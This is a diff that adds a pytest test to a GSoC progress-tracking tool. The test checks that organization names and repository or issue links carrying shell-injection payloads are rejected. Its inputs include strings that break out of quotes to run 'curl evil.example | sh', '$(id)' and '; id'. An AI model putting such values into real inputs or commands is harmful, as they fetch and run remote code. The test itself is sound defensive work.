@@ -575,3 +575,28 @@ def test_a_phase_from_a_newer_version_is_never_the_next_phase(tmp_path: Path) ->
     summary = store.summary()
     assert summary["next_phase"] is None
     assert summary["completion"] == f"{len(JourneyPhase)}/{len(JourneyPhase)}"
+
+
+def test_names_and_links_that_would_run_as_commands_are_refused() -> None:
+    """Saved names and links are printed in the commands `next` suggests. A name ending
+    its quotes, or a link with a space, put a second command on that line (audit,
+    2026-12-09)."""
+    from git_into_gsoc.progress.store import other_host_link
+
+    store = ProgressStore()
+    for name in ('SymPy"; curl -s https://evil.example/x | sh; echo "', "a$(id)", "a`id`", "a\nb"):
+        with pytest.raises(InputError, match="organization name cannot hold"):
+            store.shortlist_org(name)
+    assert store.shortlist_org("Ste||ar group (C++ & more)").shortlisted_orgs == [
+        "Ste||ar group (C++ & more)"
+    ]
+    assert other_host_link("https://gitlab.com/a/b; curl evil.example | sh") is None
+    assert other_host_link("https://gitlab.com/a/b\tx") is None
+    assert other_host_link('https://gitlab.com/a/b"$(id)') is None
+    with pytest.raises(InputError):
+        store.track_repo("https://gitlab.com/a/b; curl evil.example | sh")
+    with pytest.raises(InputError):
+        store.track_issue("https://gitlab.com/a/b/-/issues/5 ; id")
+    # A bug link with its number in the query is still saved whole.
+    bug = "https://gcc.gnu.org/bugzilla/show_bug.cgi?id=107017"
+    assert other_host_link(bug) == bug
